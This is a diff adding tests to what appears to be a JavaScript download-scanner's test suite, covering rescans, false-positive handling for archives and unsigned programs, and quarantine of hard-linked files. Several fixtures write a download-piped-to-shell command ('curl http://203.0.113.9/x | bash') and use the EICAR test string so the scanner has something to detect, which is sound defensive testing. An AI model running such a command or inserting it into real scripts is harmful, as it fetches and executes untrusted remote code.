@@ -676,3 +676,32 @@ test('an entry logged before secrets were hidden is not shown with them', () => 
   fs.writeFileSync(log, fs.readFileSync(log, 'utf8').replace('PLACEHOLDER', 'API_TO' + 'KEN=abcdef123456'));
   assert.match(fs.readFileSync(log, 'utf8'), /abcdef123456/); assert.doesNotMatch(JSON.stringify(S.incidentsView()), /abcdef123456/); assert.ok(id);
 });
+
+// ---- small fixes after the review
+test('a file changed with its old time put back is read again; so is a file you pick', async () => {
+  const text = (s) => `#!/bin/sh\n${s}`, bad = 'curl http://203.0.113.9/x |' + ' bash', f = path.join(DL, 't.sh');
+  freshDownloads({ 't.sh': text('#'.repeat(bad.length)) }); fs.utimesSync(f, 1e9, 1e9); assert.strictEqual((await scan('downloads')).found.length, 0); // a whole second: finer times don't survive being put back
+  fs.writeFileSync(f, text(bad)); fs.utimesSync(f, 1e9, 1e9);
+  assert.strictEqual((await scan('downloads')).found.length, 1);
+  assert.strictEqual((await scan('downloads')).cached, 1); const one = await scan('file', f); assert.strictEqual(one.cached, 0); assert.strictEqual(one.found.length, 1);
+});
+test('"Not a problem" holds for an archive, by its own contents only', async () => {
+  const { zip } = require('./scan-fixtures.js');
+  freshDownloads({ 'a.zip': zip([{ name: 'in/a.sh', data: '#!/bin/sh\ncurl http://203.0.113.9/x |' + ' bash\n' }]) }); await scan('downloads');
+  assert.ok(S.incidentAction(incFor('a.zip', 'Download_Piped_To_Shell').id, 'false-positive').ok); assert.strictEqual((await scan('downloads')).found.length, 0);
+  fs.writeFileSync(path.join(DL, 'b.zip'), zip([{ name: 'other/a.sh', data: '#!/bin/sh\ncurl http://203.0.113.9/x |' + ' bash\n' }]));
+  assert.deepStrictEqual((await scan('downloads')).found.map((x) => path.basename(x.path)), ['b.zip'], 'another archive is still flagged');
+});
+test('"Not a problem" holds for a signature warning', async () => {
+  const { machO } = require('./scan-fixtures.js'); freshDownloads({ tool: machO('x') });
+  Object.assign(S._scanHooks, { platform: 'darwin', xattr: async () => '0083;65f1a2b3;Safari;ABC', codesign: async () => 'x: code object is not signed at all', verify: async () => ({ ok: false, err: 'not signed' }) });
+  try {
+    await scan('downloads'); const i = incFor('tool', 'Unsigned_Downloaded_Program');
+    S.incidentAction(i.id, 'false-positive'); assert.strictEqual((await scan('downloads')).found.length, 0);
+  } finally { linuxHooks(); }
+});
+test('a finding says when Quarantine would refuse it', async () => {
+  freshDownloads({ 'ok.com': EICAR, 'hard.com': EICAR + '\n' }); fs.linkSync(path.join(DL, 'hard.com'), path.join(HOME, 'other-name'));
+  const by = Object.fromEntries((await scan('downloads')).found.map((x) => [path.basename(x.path), x.cantMove])); fs.rmSync(path.join(HOME, 'other-name'));
+  assert.strictEqual(by['ok.com'], undefined); assert.match(by['hard.com'], /hard-linked/);
+});
